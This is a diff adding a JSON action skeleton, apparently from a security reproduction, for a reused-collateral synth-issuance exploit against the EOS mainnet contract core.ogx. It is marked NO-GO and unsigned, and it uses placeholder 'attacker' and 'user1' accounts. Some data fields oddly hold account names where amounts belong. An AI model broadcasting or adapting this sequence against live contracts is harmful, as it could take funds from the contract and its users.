@@ -1,0 +1,11 @@
+{
+  "chain": "EOS mainnet",
+  "chain_id": "aca376f206b8fc25a6ed44dbdc66547c36c6c33e3a119ffbeaef943642f0e906",
+  "status": "NO-GO (no_go): admin-only oracle rate refresh required (rates stale since 2024-07-28); live expected net $0.00. Even if rates refreshed, live DEX exit mapping depegs OUSD (~$0.0003 USDT) and EOS RAM cost (~1.018 EOS/new account) exceeds exit value per reused-collateral hop. Explicitly guarded; do not broadcast.",
+  "note": "Placeholder accounts attacker/user1; unsigned action skeleton only, no keys/signatures. Exact same sequence is reproduced locally on exact mainnet WASM by local_poc.sh (fresh rates) and blocked by local_stale_control.sh (mainnet stale timestamps).",
+  "actions": [
+    {"contract": "core.ogx", "action": "issurmsynths", "authorization": ["attacker@active"], "data": {"amount": "attacker"}},
+    {"contract": "core.ogx", "action": "transferstle", "authorization": ["attacker@active"], "data": {"from": "attacker", "to": "user1", "quantity": "90000.00000000 OGX", "memo": "EX-252 reproduction"}},
+    {"contract": "core.ogx", "action": "issurmsynths", "authorization": ["user1@active"], "data": {"amount": "user1"}}
+  ]
+}
